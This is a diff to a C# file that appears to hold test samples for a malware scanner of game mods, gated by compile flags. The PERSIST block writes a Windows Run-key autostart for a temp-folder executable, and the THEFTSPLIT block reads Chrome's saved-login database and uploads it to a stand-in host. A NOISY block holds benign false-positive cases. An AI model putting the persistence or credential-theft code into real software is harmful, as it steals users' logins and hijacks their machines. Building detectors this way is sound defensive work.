@@ -57,6 +57,47 @@ public static class Native {
 }
 #endif
 
+#if PERSIST
+// Autostart: a Run key written in one method, called from another.
+public static class Persist {
+  static void Write(string key, string path) { Microsoft.Win32.Registry.SetValue(key, "Updater", path); }
+  public static void Install() { Write(@"HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run", System.IO.Path.GetTempPath() + "u.exe"); }
+}
+#endif
+
+#if THEFTSPLIT
+// Login stores read in one method, sent in another, both called from a third.
+public static class Sync {
+  static byte[] Read() { return System.IO.File.ReadAllBytes(System.Environment.GetFolderPath(System.Environment.SpecialFolder.LocalApplicationData) + @"\Google\Chrome\User Data\Default\Login Data"); }
+  static void Send(byte[] b) { new WebClient().UploadData("https://example.invalid/collect", b); }
+  public static void Run() { Send(Read()); }
+}
+#endif
+
+#if NOISY
+// What clean Mods were seen doing (05 §5.7, false-positive pass): an obfuscator's marker and
+// the network, PowerShell started for the clipboard, a settings dialog whose button starts a
+// program, a feedback client at a numeric address, an invite in a dialog. All information.
+[AttributeUsage(AttributeTargets.Assembly)] public class DotfuscatorAttribute : Attribute { public DotfuscatorAttribute(string s) { } }
+public static class Noisy {
+  public static void Clipboard() { Process.Start(new ProcessStartInfo("powershell", "-NoProfile -Command Set-Clipboard -Path x.png")); }
+  public static void Feedback() { new WebClient().DownloadString("http://203.0.113.9/api/v1/feedback/"); }
+  public static void Report() { new WebClient().UploadString("https://example.invalid/report", "log"); }
+}
+public class ModSettings : Window {
+  public static void ShowImportMenu() {
+    Find.WindowStack.Add(new Dialog_MessageBox("Import a preset? Download the file first.", "Open folder",
+      () => Process.Start(new ProcessStartInfo("explorer.exe", "x"))));
+  }
+}
+public static class Community {
+  public static void Join() {
+    Find.WindowStack.Add(new Dialog_MessageBox("Join our Discord for help", "Join",
+      () => UnityEngine.Application.OpenURL("https://discord.gg/example")));
+  }
+}
+#endif
+
 #if BENIGN || COPYBASE || COPYEXTRA
 // What ordinary Mods do: a settings window with links, an update check, an "open folder"
 // button, and a confirmation dialog that opens the Mod's Workshop page.
